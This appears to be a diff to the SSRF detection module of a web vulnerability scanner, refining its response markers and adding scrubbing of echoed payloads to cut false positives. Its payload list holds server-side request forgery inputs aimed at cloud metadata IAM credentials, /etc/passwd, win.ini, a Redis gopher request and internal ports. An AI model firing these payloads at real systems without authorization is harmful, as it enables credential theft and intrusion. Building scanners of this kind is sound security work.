@@ -1,16 +1,14 @@
-from sqmapx.utils.logger import setup_logger
-
-log = setup_logger()
+from loguru import logger as log
 
 PAYLOADS = [
-    ("http://127.0.0.1", ["localhost", "127.0.0.1", "connection refused", "root:x:0:0"]),
-    ("http://localhost", ["localhost", "127.0.0.1", "connection refused"]),
+    ("http://127.0.0.1", ["connection refused", "root:x:0:0", "winerror 10061"]),
+    ("http://localhost", ["connection refused", "winerror 10061"]),
     ("http://169.254.169.254/latest/meta-data/", ["ami-", "instance-id", "iam/"]),
     ("http://169.254.169.254/latest/meta-data/iam/security-credentials/", ["AccessKeyId", "SecretAccessKey"]),
-    ("http://127.0.0.1:22", ["ssh", "connection refused"]),
-    ("http://127.0.0.1:3306", ["mysql", "connection refused"]),
-    ("http://127.0.0.1:6379", ["redis", "connection refused"]),
-    ("http://[::1]", ["localhost", "ipv6", "connection refused"]),
+    ("http://127.0.0.1:22", ["ssh-", "connection refused", "winerror 10061"]),
+    ("http://127.0.0.1:3306", ["mysql", "connection refused", "winerror 10061"]),
+    ("http://127.0.0.1:6379", ["redis", "connection refused", "winerror 10061"]),
+    ("http://[::1]", ["connection refused", "winerror 10061"]),
     ("file:///etc/passwd", ["root:x:0:0", "/bin/bash"]),
     ("file:///c:/windows/win.ini", ["[extensions]", "[fonts]"]),
     ("gopher://127.0.0.1:6379/_INFO", ["redis_version", "# Server"]),
@@ -18,11 +16,12 @@ PAYLOADS = [
 ]
 
 TIMING_PAYLOADS = [
-    "http://127.0.0.1:9999",   # closed port → connection refused fast
-    "http://10.255.255.1",       # unreachable internal IP → hangs
+    "http://127.0.0.1:9999",   # closed port -> fast reset/refusal
+    "http://10.255.255.1",     # unreachable internal IP -> hangs
     "http://192.168.1.1",
     "http://172.16.0.1",
 ]
+
 
 class SsrfDetector:
     def __init__(self, requester, cfg):
@@ -50,14 +49,17 @@ class SsrfDetector:
             return findings
         base_time = baseline["elapsed"]
         base_text = baseline["text"]
+        base_low = base_text.lower()
 
-        # 1. Output-based detection
+        # 1. Output-based detection (scrub echoed payload to avoid reflection FPs)
         for payload, markers in PAYLOADS:
             r = await self._send(method, url, param, payload, params)
             if not r:
                 continue
+            scrubbed_low = r["text"].replace(payload, "").lower()
             for marker in markers:
-                if marker in r["text"] and marker not in base_text:
+                ml = marker.lower()
+                if ml in scrubbed_low and ml not in base_low:
                     findings.append({
                         "param": param,
                         "type": "ssrf",
@@ -70,7 +72,7 @@ class SsrfDetector:
                     log.success(f"[ssrf] param={param} payload={payload} marker={marker}")
                     return findings
 
-        # 2. Timing-based detection (unreachable internal IP → delay)
+        # 2. Timing-based detection (unreachable internal IP -> delay)
         for payload in TIMING_PAYLOADS:
             r = await self._send(method, url, param, payload, params)
             if not r:
